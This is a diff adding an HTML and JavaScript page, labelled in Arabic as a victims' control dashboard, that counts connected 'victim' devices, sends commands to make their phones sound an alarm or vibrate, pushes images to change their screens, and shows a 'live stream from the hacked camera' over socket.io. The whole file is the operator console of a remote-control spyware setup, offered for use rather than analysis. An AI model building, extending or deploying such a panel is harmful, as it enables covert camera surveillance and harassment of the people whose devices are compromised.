@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Hacker Admin Panel</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: monospace; padding: 20px; text-align: right; direction: rtl; }
+        .control-panel { border: 1px solid #0f0; padding: 20px; margin-bottom: 20px; }
+        button { background: #0f0; color: #000; padding: 10px 20px; border: none; cursor: pointer; margin-left: 10px; font-weight: bold; font-family: monospace; }
+        button:hover { background: #0a0; }
+        #live-view { width: 400px; border: 2px solid red; display: block; margin-top: 10px; }
+        .status-box { color: yellow; font-size: 1.2em; margin-bottom: 10px; }
+    </style>
+</head>
+<body>
+    <h1>لوحة التحكم في الضحايا (DASHBOARD)</h1>
+    
+    <div class="control-panel">
+        <div class="status-box">
+            عدد الأجهزة المتصلة حالياً: <span id="victim-count">0</span>
+        </div>
+        
+        <h3>الأوامر المباشرة:</h3>
+        <button onclick="send('alarm')">تشغيل الإنذار 🔊</button>
+        <button onclick="send('vibrate')">هز الجوال 📱</button>
+        
+        <input type="file" id="imageInput" style="display:none;" accept="image/*" onchange="uploadImage(this)">
+        <button onclick="document.getElementById('imageInput').click()">إرسال صورة للضحية! 🖼️</button>
+    </div>
+    
+    <h3>البث الحي من الكاميرا المخترقة:</h3>
+    <img id="live-view" src="" alt="بانتظار البث...">
+
+    <!-- تحميل المكتبة أولاً -->
+    <script src="/socket.io/socket.io.js"></script>
+    
+    <script>
+        // تعريف السوكيت مرة واحدة فقط في البداية
+        const socket = io();
+
+        // 1. تحديث عداد المتصلين
+        socket.on('update-count', (count) => {
+            // نطرح 1 من العدد الإجمالي لأن الأدمين نفسه يعتبر متصلاً (Client)
+            // إذا كنت تفتح صفحة الأدمين وصفحة الضحية من نفس الجهاز، سيظهر العدد 2
+            let realVictims = count > 0 ? count - 1 : 0; 
+            document.getElementById('victim-count').innerText = realVictims;
+        });
+
+        // 2. إرسال الأوامر النصية
+        function send(cmd) { 
+            console.log("Sending command:", cmd);
+            socket.emit('admin-command', cmd); 
+        }
+
+        // 3. معالجة وإرسال الصور
+  function uploadImage(input) {
+
+    const file = input.files[0];
+
+    const reader = new FileReader();
+
+   
+
+    reader.onload = function(e) {
+
+        const imageData = e.target.result; // هذا هو نص الـ Base64 للصورة
+
+        // إرسال الصورة مع أمر خاص
+
+        socket.emit('admin-command', { type: 'change-bg', data: imageData });
+
+    };
+
+   
+
+    reader.readAsDataURL(file);
+
+}
+
+        // 4. استقبال البث الحي
+        socket.on('display-stream', (frame) => {
+            document.getElementById('live-view').src = frame;
+        });
+    </script>
+</body>
+</html>
